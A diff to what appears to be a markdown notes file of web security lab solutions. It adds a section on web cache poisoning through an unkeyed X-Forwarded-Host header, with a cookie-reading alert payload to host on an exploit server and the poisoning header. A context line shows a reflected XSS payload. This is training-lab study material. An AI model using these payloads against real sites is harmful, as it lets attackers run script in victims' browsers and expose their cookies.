@@ -358,6 +358,24 @@ GET /?utm_content='/><script>alert(1)</script>
 
 ---
 
+### Web cache poisoning with an unkeyed header
+
+**Methodology:** The `X-Forwarded-Host` header is unkeyed but is used to build the absolute URL for importing `/resources/js/tracking.js`. Host a malicious `tracking.js` on the exploit server, then poison the cache by sending the header pointing at it so victims load your script.
+
+**Payload(s):**
+
+Malicious JS hosted at `/resources/js/tracking.js` on exploit server:
+```
+alert(document.cookie)
+```
+
+Unkeyed header to poison the cache:
+```
+X-Forwarded-Host: YOUR-EXPLOIT-SERVER-ID.exploit-server.net
+```
+
+---
+
 ## Insecure deserialization
 
 ### Arbitrary object injection in PHP
